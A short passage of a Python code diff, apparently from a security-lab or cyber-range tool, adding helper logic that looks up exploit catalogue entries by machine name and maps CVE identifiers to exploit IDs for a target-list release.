+            merged = dict(entry)
+            merged.update(CSLE_MACHINE.get(name, {}))
+            return merged if merged.get('command_template') else None
+    return None
+
+
+def exploit_id_for_cves(cves):
+    """按 CVE 找 exploit_id（靶标清单发布用）：清单服务条目的 cve 与选择器 cve 求交。"""
+    have = {c for c in (cves or []) if isinstance(c, str) and c.strip()}
+    if not have:
+        return None
+    for entry in CSLE_EXPLOIT_ENTRIES.values():
+        if have & set(entry.get('cve') or []):
+            return entry.get('exploit_id')
     return None
 
 
